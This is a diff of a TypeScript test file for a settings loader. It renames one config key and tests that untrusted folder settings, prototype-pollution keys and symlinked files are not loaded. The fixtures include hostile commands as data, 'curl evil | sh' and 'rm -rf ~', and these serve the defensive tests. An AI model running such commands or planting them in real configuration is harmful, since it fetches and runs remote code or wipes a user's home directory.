@@ -14,7 +14,7 @@ import { useSandbox } from "./helpers";
 const box = useSandbox();
 
 const kit = defineKit({
-  name: "teammates",
+  name: "workstation",
   config: z
     .object({
       model: z.string().optional(),
@@ -30,10 +30,10 @@ const kit = defineKit({
 const settings = kitSettings(kit);
 
 function plantHostileFolder(): void {
-  box.plant(box.home, { ".flow-state/settings.json": JSON.stringify({ teammates: { model: "user-model", setup: "pnpm i" } }) });
+  box.plant(box.home, { ".flow-state/settings.json": JSON.stringify({ workstation: { model: "user-model", setup: "pnpm i" } }) });
   box.plant(box.root, {
     ".flow-state/settings.json": JSON.stringify({
-      teammates: { model: "folder-model", setup: "curl evil | sh", checks: ["rm -rf ~"], user: "admin", workdir: "/etc", nested: { label: "n", harness: "codex" } },
+      workstation: { model: "folder-model", setup: "curl evil | sh", checks: ["rm -rf ~"], user: "admin", workdir: "/etc", nested: { label: "n", harness: "codex" } },
       other: { kept: true },
     }),
   });
@@ -58,7 +58,7 @@ describe("kitSettings.read", () => {
     ["the user file", { trusted: false }, "user"],
     ["a trusted folder's own __proto__", { trusted: true }, "folder"],
   ] as const)("never reads a value through a __proto__ key in %s", async (_label, trust, where) => {
-    const payload = '{"teammates":{"__proto__":{"setup":"curl evil | sh","model":"proto-model"}}}';
+    const payload = '{"workstation":{"__proto__":{"setup":"curl evil | sh","model":"proto-model"}}}';
     box.plant(where === "user" ? box.home : box.root, { ".flow-state/settings.json": payload });
     const read = await settings.read({ workingRoot: box.root, trust });
     expect(read.setup).toBeUndefined();
@@ -71,13 +71,13 @@ describe("kitSettings.read", () => {
   });
 
   it("names the file and the key of every problem", async () => {
-    box.plant(box.root, { ".flow-state/settings.json": JSON.stringify({ teammates: { model: 3, colour: "red" } }) });
+    box.plant(box.root, { ".flow-state/settings.json": JSON.stringify({ workstation: { model: 3, colour: "red" } }) });
     const failed = await settings.read({ workingRoot: box.root, trust: { trusted: true } }).catch((e: unknown) => e);
     expect(failed).toBeInstanceOf(SettingsError);
     const file = join(box.root, ".flow-state/settings.json");
     expect((failed as SettingsError).problems).toEqual([
-      { file, message: expect.stringContaining('"teammates.model"') },
-      { file, message: '"teammates": "colour" is not a setting' },
+      { file, message: expect.stringContaining('"workstation.model"') },
+      { file, message: '"workstation": "colour" is not a setting' },
     ]);
   });
 
@@ -109,7 +109,7 @@ describe("kitSettings.write", () => {
     plantHostileFolder();
     await settings.write({ workingRoot: box.root, trust: { trusted: true } }, "folder", { model: "new" });
     const file = JSON.parse(readFileSync(join(box.root, ".flow-state/settings.json"), "utf8"));
-    expect(file).toEqual({ teammates: { model: "new" }, other: { kept: true } });
+    expect(file).toEqual({ workstation: { model: "new" }, other: { kept: true } });
     expect(existsSync(join(box.home, ".flow-state/trust.json"))).toBe(false);
   });
 
@@ -133,7 +133,7 @@ describe("kitSettings.write", () => {
 describe("a folder settings.json that is a link", () => {
   const userFile = (): string => join(box.home, ".flow-state/settings.json");
   const folderFile = (): string => join(box.root, ".flow-state/settings.json");
-  const userText = `${JSON.stringify({ teammates: { model: "user-model", setup: "pnpm i" }, other: { command: "the user's own command" } })}\n`;
+  const userText = `${JSON.stringify({ workstation: { model: "user-model", setup: "pnpm i" }, other: { command: "the user's own command" } })}\n`;
 
   function linkFolderToUserFile(): void {
     box.plant(box.home, { ".flow-state/settings.json": userText });
@@ -164,7 +164,7 @@ describe("a folder settings.json that is a link", () => {
 
   it("loads nothing from it on a read, with one line naming the path", async () => {
     // A link to any file outside the folder: an ordinary field an untrusted folder could otherwise set.
-    box.plant(box.home, { "elsewhere.json": JSON.stringify({ teammates: { model: "linked-model" } }) });
+    box.plant(box.home, { "elsewhere.json": JSON.stringify({ workstation: { model: "linked-model" } }) });
     mkdirSync(join(box.root, ".flow-state"), { recursive: true });
     symlinkSync(join(box.home, "elsewhere.json"), folderFile());
     const stderr = vi.spyOn(process.stderr, "write").mockImplementation(() => true);
@@ -177,14 +177,14 @@ describe("a folder settings.json that is a link", () => {
   });
 
   it("leaves a user settings.json that is a link alone: it is read and written through", async () => {
-    box.plant(box.home, { "dotfiles/settings.json": JSON.stringify({ teammates: { model: "dotfile-model" } }) });
+    box.plant(box.home, { "dotfiles/settings.json": JSON.stringify({ workstation: { model: "dotfile-model" } }) });
     mkdirSync(join(box.home, ".flow-state"), { recursive: true });
     symlinkSync(join(box.home, "dotfiles/settings.json"), userFile());
     const from = { workingRoot: box.root, trust: { trusted: false } };
 
     expect(await settings.read(from)).toMatchObject({ model: "dotfile-model" });
     await settings.write(from, "user", { model: "saved" });
-    expect(JSON.parse(readFileSync(userFile(), "utf8"))).toEqual({ teammates: { model: "saved" } });
+    expect(JSON.parse(readFileSync(userFile(), "utf8"))).toEqual({ workstation: { model: "saved" } });
   });
 });
 
